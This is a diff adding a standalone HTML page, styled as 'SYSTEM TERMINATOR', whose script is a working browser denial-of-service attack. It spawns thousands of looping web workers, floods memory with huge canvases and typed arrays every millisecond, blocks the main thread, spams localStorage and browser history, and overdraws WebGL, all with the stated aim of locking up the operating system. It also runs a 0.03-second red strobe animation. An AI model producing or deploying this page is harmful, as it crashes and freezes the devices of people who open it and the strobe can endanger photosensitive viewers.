@@ -1,0 +1,184 @@
+
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SYSTEM TERMINATOR: KERNEL EDITION 🏎️🔥</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @keyframes strobe {
+            0% { background-color: #000; }
+            50% { background-color: #ff0000; }
+            100% { background-color: #000; }
+        }
+        .crash-mode {
+            animation: strobe 0.03s infinite;
+        }
+        .glitch {
+            text-shadow: 4px 4px #ff0000, -4px -4px #00ff00;
+            animation: shake 0.05s infinite;
+        }
+        @keyframes shake {
+            0% { transform: translate(0,0); }
+            25% { transform: translate(15px, 15px); }
+            50% { transform: translate(-15px, -15px); }
+            75% { transform: translate(15px, -15px); }
+            100% { transform: translate(0,0); }
+        }
+        .glass-dark {
+            background: rgba(0, 0, 0, 0.95);
+            backdrop-filter: blur(40px);
+            border: 3px solid #ff0000;
+        }
+    </style>
+</head>
+<body id="body" class="bg-black text-white min-h-screen flex items-center justify-center p-6 font-mono overflow-hidden">
+
+    <div id="main-card" class="max-w-md w-full glass-dark rounded-[3rem] p-10 shadow-[0_0_200px_rgba(255,0,0,1)] transition-all">
+        <div class="text-center mb-10">
+            <h1 id="title" class="text-6xl font-black mb-2 italic tracking-tighter text-red-600">
+                TOTAL DEAD
+            </h1>
+            <p class="text-red-400 text-[10px] uppercase tracking-[0.5em] animate-pulse">Bypassing Chromium Sandbox...</p>
+        </div>
+
+        <div class="space-y-6">
+            <!-- CPU VOID -->
+            <div class="bg-red-950/60 p-6 rounded-3xl border border-red-500">
+                <div class="flex justify-between items-center mb-4">
+                    <span class="text-xs font-bold text-red-500 text-shadow">THREAD EXHAUSTION</span>
+                    <span id="thread-count" class="text-xs bg-red-600 px-3 py-1 rounded-full text-black font-black">4096X</span>
+                </div>
+                <input type="range" id="cpu-slider" min="1" max="8192" value="4096" class="w-full h-2 bg-gray-800 rounded-lg appearance-none cursor-pointer accent-red-600">
+            </div>
+
+            <!-- RAM OBLIVION -->
+            <div class="bg-red-950/60 p-6 rounded-3xl border border-red-500">
+                <div class="flex justify-between items-center mb-4">
+                    <span class="text-xs font-bold text-red-500">SWAP SATURATION</span>
+                    <span id="ram-usage" class="text-xs bg-red-600 px-3 py-1 rounded-full text-black font-black">0 GB</span>
+                </div>
+                <button id="crash-ram" class="w-full bg-red-600 hover:bg-red-500 py-4 rounded-2xl transition-all font-black text-sm uppercase tracking-widest text-black mb-2 shadow-[0_0_20px_rgba(255,0,0,0.5)]">
+                    TOTAL SYSTEM FLOOD ☢️
+                </button>
+            </div>
+
+            <!-- THE RESTART BUTTON -->
+            <button id="stress-toggle" class="w-full py-8 rounded-[2.5rem] bg-white text-black text-3xl font-black uppercase tracking-tighter hover:bg-red-600 hover:text-white transition-all transform active:scale-90 shadow-[0_0_50px_rgba(255,255,255,0.8)]">
+                FORCE RESTART 🏎️💥
+            </button>
+        </div>
+
+        <div id="status-msg" class="mt-8 text-center text-[10px] text-red-600 font-black uppercase tracking-[0.2em]">
+            SYSTEM STABILITY: 0.1% 💀
+        </div>
+    </div>
+
+    <script>
+        let workers = [];
+        let memoryFlood = [];
+        let isStressing = false;
+        const body = document.getElementById('body');
+        const cpuSlider = document.getElementById('cpu-slider');
+        const threadDisplay = document.getElementById('thread-count');
+        const stressToggle = document.getElementById('stress-toggle');
+        const ramBtn = document.getElementById('crash-ram');
+        const ramDisplay = document.getElementById('ram-usage');
+        const statusMsg = document.getElementById('status-msg');
+        const mainCard = document.getElementById('main-card');
+
+        // Worker: High-priority recursion that locks thread scheduling
+        const workerBlob = new Blob([`
+            onmessage = function() {
+                const sab = new SharedArrayBuffer(4);
+                const int32 = new Int32Array(sab);
+                function deep() {
+                    for(let i=0; i<100000; i++) Atomics.add(int32, 0, 1);
+                    setTimeout(deep, 0);
+                }
+                deep();
+                while(true) { 
+                    const x = new Uint32Array(1000000);
+                    crypto.getRandomValues(x);
+                }
+            }
+        `], { type: 'text/javascript' });
+        const workerUrl = URL.createObjectURL(workerBlob);
+
+        cpuSlider.oninput = () => threadDisplay.innerText = `${cpuSlider.value}X`;
+
+        function absoluteFlood() {
+            try {
+                // Using Canvas-backed buffers (often escapes V8 limits)
+                for(let i=0; i<20; i++) {
+                    const c = document.createElement('canvas');
+                    c.width = 8192;
+                    c.height = 8192;
+                    const ctx = c.getContext('2d');
+                    ctx.fillStyle = 'red';
+                    ctx.fillRect(0,0, 8192, 8192);
+                    memoryFlood.push(c);
+                }
+                // Direct Buffer allocation
+                const massive = new BigInt64Array(200000000); // ~1.6GB
+                memoryFlood.push(massive);
+                
+                ramDisplay.innerText = `${(memoryFlood.length * 1.6).toFixed(1)} GB`;
+                statusMsg.innerText = "PRESSURE: MAXIMUM 🌊";
+            } catch(e) {
+                statusMsg.innerText = "OS LOCKUP INITIATED 💀";
+            }
+        }
+
+        ramBtn.onclick = () => {
+            setInterval(absoluteFlood, 1);
+            ramBtn.innerText = "CRITICAL... ☢️";
+        };
+
+        stressToggle.onclick = () => {
+            isStressing = true;
+            body.classList.add('crash-mode');
+            mainCard.classList.add('glitch');
+            stressToggle.innerText = "FORCE RESTART... 🏎️💨";
+            
+            // 1. Thread Exhaustion (Maxed)
+            const count = parseInt(cpuSlider.value);
+            for (let i = 0; i < count; i++) {
+                const w = new Worker(workerUrl);
+                w.postMessage('go');
+                workers.push(w);
+            }
+
+            // 2. Synchronous Lockup with Storage Spam
+            setInterval(() => {
+                const start = Date.now();
+                while (Date.now() - start < 500) {
+                    Math.tan(Math.atan(Math.random()));
+                }
+                // Attempt to fill LocalStorage to trigger IO wait
+                try { localStorage.setItem(Date.now(), "X".repeat(1024*1024)); } catch(e) {}
+            }, 0);
+
+            // 3. Recursive History/Location Spam (Forces UI process hang)
+            setInterval(() => {
+                history.pushState(null, "", "#" + Math.random());
+            }, 10);
+
+            // 4. Heavy GPU Overdraw
+            const canvas = document.createElement('canvas');
+            const gl = canvas.getContext('webgl2');
+            function ultimateMelt() {
+                if(gl) {
+                    for(let i=0; i<100000; i++) {
+                        gl.clearColor(1, 0, 0, 1);
+                        gl.clear(gl.COLOR_BUFFER_BIT);
+                    }
+                }
+                absoluteFlood();
+                requestAnimationFrame(ultimateMelt);
+            }
+            ultimateMelt();
+        };
+    </script>
+</body>
+</html>
